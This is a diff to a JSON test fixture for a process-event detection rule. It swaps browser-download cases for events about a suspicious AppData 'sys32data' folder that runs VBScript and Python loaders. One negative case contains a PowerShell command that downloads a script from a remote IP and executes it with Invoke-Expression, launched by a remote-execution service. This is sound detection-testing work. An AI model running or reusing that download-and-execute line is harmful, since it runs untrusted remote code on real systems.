@@ -1,7 +1,9 @@
 [
-  {"expect_match": true, "event": {"Image": "C:\\Users\\victim\\Downloads\\invoice_update.exe", "ParentImage": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}},
-  {"expect_match": true, "event": {"Image": "C:\\Windows\\System32\\msiexec.exe", "ParentImage": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe", "CommandLine": "msiexec.exe /i \"C:\\Users\\victim\\AppData\\Local\\Temp\\Temporary Internet Files\\setup.msi\""}},
-  {"expect_match": false, "event": {"Image": "C:\\Users\\victim\\Downloads\\invoice_update.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}},
-  {"expect_match": false, "event": {"Image": "C:\\Program Files\\App\\app.exe", "ParentImage": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"}},
-  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "cmd.exe /c dir", "ParentImage": "C:\\Windows\\explorer.exe"}}
+  {"expect_match": true, "event": {"Image": "C:\\Windows\\System32\\wscript.exe", "CommandLine": "wscript.exe \"C:\\Users\\user\\AppData\\Roaming\\sys32data\\loader.vbs\""}},
+  {"expect_match": true, "event": {"Image": "C:\\Users\\user\\AppData\\Roaming\\sys32data\\bin\\pythonw.exe", "CommandLine": "pythonw.exe C:\\Users\\user\\AppData\\Roaming\\sys32data\\sys32.py"}},
+  {"expect_match": true, "event": {"Image": "C:\\Users\\user\\AppData\\Roaming\\sys32data\\bin\\python.exe", "CommandLine": "python.exe C:\\Users\\user\\AppData\\Roaming\\sys32data\\call2.py"}},
+  {"expect_match": false, "event": {"Image": "C:\\Users\\user\\Downloads\\invoice_update.exe", "ParentImage": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", "CommandLine": "invoice_update.exe"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ParentImage": "C:\\Windows\\RemComSvc.exe", "CommandLine": "powershell.exe -c Invoke-Expression (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a.ps1')"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "notepad.exe C:\\Users\\user\\AppData\\Roaming\\sys32data\\accounts.txt"}},
+  {"expect_match": false, "event": {"Image": "C:\\Windows\\System32\\wscript.exe", "CommandLine": "wscript.exe C:\\scripts\\logon.vbs"}}
 ]
